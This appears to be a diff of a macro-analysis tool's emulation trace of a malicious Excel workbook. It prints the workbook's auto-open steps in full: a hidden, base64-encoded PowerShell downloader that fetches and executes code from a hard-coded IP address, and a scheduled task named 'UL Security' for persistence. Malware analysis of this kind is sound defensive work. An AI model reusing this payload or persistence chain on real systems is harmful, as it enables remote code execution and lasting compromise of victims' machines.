AoACQAYgAtAGoATwBJAG4AJwAnACkA"
-PCODE:Module1:Debugging:47                       , HostAction        , Workbook_Open[Scripting.TextStream].Write("powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0AJwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbwB3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABUAHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuADAAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4ASABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQBnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAFIAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUAQgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcgBlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBNAC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAEgAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsAQwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANABEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAGMASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0AKAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZwAoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAuADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwACIAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkAKwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIAAoACQAYgAtAGoATwBJAG4AJwAnACkA")
-PCODE:Module1:Debugging:48                       , HostAction        , Workbook_Open[Scripting.TextStream].Close
-PCODE:Module1:Debugging:53                       , FullEvaluation    , Fileout[WMI.Service] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
-PCODE:Module1:Debugging:54                       , FullEvaluation    , strComputer[WMI.Win32_ProcessStartup] -> Fileout[WMI.Service].Get("Win32_ProcessStartup")
-PCODE:Module1:Debugging:57                       , FullEvaluation    , objStartup[WMI.Win32_Process] -> GetObject("winmgmts:\\\\.\\root\\cimv2:Win32_Process")
-PCODE:Module1:Debugging:58                       , HostAction        , objStartup[WMI.Win32_Process].Create("powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0AJwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbwB3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABUAHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuADAAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4ASABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQBnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAFIAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUAQgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcgBlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBNAC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAEgAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsAQwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANABEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAGMASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0AKAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZwAoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAuADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwACIAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkAKwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIAAoACQAYgAtAGoATwBJAG4AJwAnACkA", Null, HIDDEN_WINDOW, SpawnInstance_)
-PCODE:Module1:XML:79                             , PartialEvaluation , objProcess("username")
-PCODE:Module1:XML:112                            , FullEvaluation    , Persist -> CreateObject("Scripting.FileSystemObject")
-PCODE:Module1:XML:114                            , FullEvaluation    , Workbook_Open[Scripting.TextStream] -> Persist[Scripting.FileSystemObject].CreateTextFile("C:\\Users\\Public\\config.xml", true, true)
-PCODE:Module1:XML:115                            , HostAction        , Workbook_Open[Scripting.TextStream].Write(ShowWindow)
-PCODE:Module1:XML:116                            , HostAction        , Workbook_Open[Scripting.TextStream].Close
-PCODE:Module1:Persist:128                        , FullEvaluation    , Fileout[WMI.Service] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
-PCODE:Module1:Persist:130                        , FullEvaluation    , strComputer[WMI.Win32_ProcessStartup] -> Fileout[WMI.Service].Get("Win32_ProcessStartup")
-PCODE:Module1:Persist:133                        , FullEvaluation    , objStartup[WMI.Win32_Process] -> GetObject("winmgmts:\\\\.\\root\\cimv2:Win32_Process")
-PCODE:Module1:Persist:134                        , HostAction        , objStartup[WMI.Win32_Process].Create("Powershell.exe -ep Bypass -WindowStyle Hidden -nop -noexit -c Invoke-Command -ScriptBlock { schtasks /create /XML C:\\Users\\Public\\config.xml /TN \'UL Security\'}", Null, HIDDEN_WINDOW, SpawnInstance_)
+PCODE:Module1:Auto_Open:1                        , CallEvaluation    , Debugging()
+PCODE:Module1:Auto_Open:2                        , CallEvaluation    , Persist()
+PCODE:Module1:Auto_Open:3                        , CallEvaluation    , XML()
+PCODE:Module1:Workbook_Open:7                    , CallEvaluation    , Debugging()
+PCODE:Module1:Workbook_Open:8                    , CallEvaluation    , Persist()
+PCODE:Module1:Workbook_Open:9                    , CallEvaluation    , XML()
+PCODE:Module1:Debugging:16                       , FullEvaluation    , fso -> CreateObject("Scripting.FileSystemObject")
+PCODE:Module1:Debugging:18                       , FullEvaluation    , Fileout[Scripting.TextStream] -> fso[Scripting.FileSystemObject].CreateTextFile("C:\\Users\\Public\\UL.ps1", true, true)
+PCODE:Module1:Debugging:47                       , StringValue       , Str -> "powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0AJwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbwB3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABUAHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuADAAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4ASABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQBnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAFIAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUAQgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcgBlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBNAC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAEgAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsAQwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANABEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAGMASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0AKAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZwAoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAuADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwACIAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkAKwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIAAoACQAYgAtAGoATwBJAG4AJwAnACkA"
+PCODE:Module1:Debugging:47                       , HostAction        , Fileout[Scripting.TextStream].Write("powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0AJwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbwB3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABUAHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuADAAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4ASABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQBnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAFIAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUAQgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcgBlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBNAC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAEgAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsAQwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANABEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAGMASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0AKAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZwAoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAuADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwACIAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkAKwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIAAoACQAYgAtAGoATwBJAG4AJwAnACkA")
+PCODE:Module1:Debugging:48                       , HostAction        , Fileout[Scripting.TextStream].Close
+PCODE:Module1:Debugging:53                       , FullEvaluation    , objWMIService[WMI.Service] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
+PCODE:Module1:Debugging:54                       , FullEvaluation    , objStartup[WMI.Win32_ProcessStartup] -> objWMIService[WMI.Service].Get("Win32_ProcessStartup")
+PCODE:Module1:Debugging:57                       , FullEvaluation    , objProcess[WMI.Win32_Process] -> GetObject("winmgmts:\\\\.\\root\\cimv2:Win32_Process")
+PCODE:Module1:Debugging:58                       , HostAction        , objProcess[WMI.Win32_Process].Create("powershell.exe -NoP -sta -NonI -W Hidden -Enc JAB3AEMAPQBOAGUAdwAtAE8AQgBKAGUAQwB0ACAAUwBZAHMAdABFAE0ALgBOAEUAVAAuAFcARQBiAEMAbABJAEUATgBUADsAJAB1AD0AJwBNAG8AegBpAGwAbABhAC8ANQAuADAAIAAoAFcAaQBuAGQAbwB3AHMAIABOAFQAIAA2AC4AMQA7ACAAVwBPAFcANgA0ADsAIABUAHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuADAAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4ASABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQBnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAFIAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUAQgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcgBlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBNAC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAEgAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsAQwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANABEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAGMASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0AKAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZwAoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAuADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwACIAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkAKwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIAAoACQAYgAtAGoATwBJAG4AJwAnACkA", Null, objConfig, intProcessID)
+PCODE:Module1:XML:79                             , EnvEmulation      , Environ("username") -> "Public"
+PCODE:Module1:XML:112                            , FullEvaluation    , fso -> CreateObject("Scripting.FileSystemObject")
+PCODE:Module1:XML:114                            , FullEvaluation    , Fileout[Scripting.TextStream] -> fso[Scripting.FileSystemObject].CreateTextFile("C:\\Users\\Public\\config.xml", true, true)
+PCODE:Module1:XML:115                            , StringValue       , St -> "<?xml version=\'1.0\' encoding=\'UTF-16\'?><Task version=\'1.2\' xmlns=\'http://schemas.microsoft.com/windows/2004/02/mit/task\'>  <RegistrationInfo>    <Date>2016-06-14T10:22:08</Date>    <Author>UL</Author> </RegistrationInfo>  <Triggers>   <CalendarTrigger>       <StartBoundary>2016-06-21T11:00:00</StartBoundary>       <Enabled>true</Enabled>      <ScheduleByDay>        <DaysInterval>1</DaysInterval>     </ScheduleByDay>    </CalendarTrigger>  </Triggers>  <Principals>    <Principal id=\'Author\'>      <UserId>GLOBAL\\Public</UserId>      <LogonType>InteractiveToken</LogonType>      <RunLevel>LeastPrivilege</RunLevel>    </Principal>  </Principals>  <Settings>    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>    <AllowHardTerminate>true</AllowHardTerminate>    <StartWhenAvailable>false</StartWhenAvailable>    <RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>    <IdleSettings>      <StopOnIdleEnd>true</StopOnIdleEnd>      <RestartOnIdle>false</RestartOnIdle>    </IdleSettings>    <AllowStartOnDemand>true</AllowStartOnDemand>    <Enabled>true</Enabled>    <Hidden>false</Hidden>    <RunOnlyIfIdle>false</RunOnlyIfIdle>    <WakeToRun>false</WakeToRun>    <ExecutionTimeLimit>P3D</ExecutionTimeLimit>    <Priority>7</Priority>  </Settings>  <Actions Context=\'Author\'>    <Exec>      <Command>powershell.exe</Command>      <Arguments>-ep Bypass -WindowStyle Hidden -nop -noexit -File C:\\Users\\Public\\UL.ps1</Arguments>    </Exec>  </Actions></Task>"
+PCODE:Module1:XML:115                            , HostAction        , Fileout[Scripting.TextStream].Write("<?xml version=\'1.0\' encoding=\'UTF-16\'?><Task version=\'1.2\' xmlns=\'http://schemas.microsoft.com/windows/2004/02/mit/task\'>  <RegistrationInfo>    <Date>2016-06-14T10:22:08</Date>    <Author>UL</Author> </RegistrationInfo>  <Triggers>   <CalendarTrigger>       <StartBoundary>2016-06-21T11:00:00</StartBoundary>       <Enabled>true</Enabled>      <ScheduleByDay>        <DaysInterval>1</DaysInterval>     </ScheduleByDay>    </CalendarTrigger>  </Triggers>  <Principals>    <Principal id=\'Author\'>      <UserId>GLOBAL\\Public</UserId>      <LogonType>InteractiveToken</LogonType>      <RunLevel>LeastPrivilege</RunLevel>    </Principal>  </Principals>  <Settings>    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>    <AllowHardTerminate>true</AllowHardTerminate>    <StartWhenAvailable>false</StartWhenAvailable>    <RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>    <IdleSettings>      <StopOnIdleEnd>true</StopOnIdleEnd>      <RestartOnIdle>false</RestartOnIdle>    </IdleSettings>    <AllowStartOnDemand>true</AllowStartOnDemand>    <Enabled>true</Enabled>    <Hidden>false</Hidden>    <RunOnlyIfIdle>false</RunOnlyIfIdle>    <WakeToRun>false</WakeToRun>    <ExecutionTimeLimit>P3D</ExecutionTimeLimit>    <Priority>7</Priority>  </Settings>  <Actions Context=\'Author\'>    <Exec>      <Command>powershell.exe</Command>      <Arguments>-ep Bypass -WindowStyle Hidden -nop -noexit -File C:\\Users\\Public\\UL.ps1</Arguments>    </Exec>  </Actions></Task>")
+PCODE:Module1:XML:116                            , HostAction        , Fileout[Scripting.TextStream].Close
+PCODE:Module1:Persist:128                        , FullEvaluation    , objWMIService[WMI.Service] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
+PCODE:Module1:Persist:130                        , FullEvaluation    , objStartup[WMI.Win32_ProcessStartup] -> objWMIService[WMI.Service].Get("Win32_ProcessStartup")
+PCODE:Module1:Persist:133                        , FullEvaluation    , objProcess[WMI.Win32_Process] -> GetObject("winmgmts:\\\\.\\root\\cimv2:Win32_Process")
+PCODE:Module1:Persist:134                        , HostAction        , objProcess[WMI.Win32_Process].Create("Powershell.exe -ep Bypass -WindowStyle Hidden -nop -noexit -c Invoke-Command -ScriptBlock { schtasks /create /XML C:\\Users\\Public\\config.xml /TN \'UL Security\'}", Null, objConfig, intProcessID)
 PCODE:ThisWorkbook                              , Decode          , compiled_size=963, body_size=160, lines=1, instructions=1
 PCODE:Sheet1                                    , Decode          , compiled_size=963, body_size=160, lines=1, instructions=1
 PCODE:Module2                                   , Decode          , compiled_size=795, body_size=160, lines=1, instructions=1
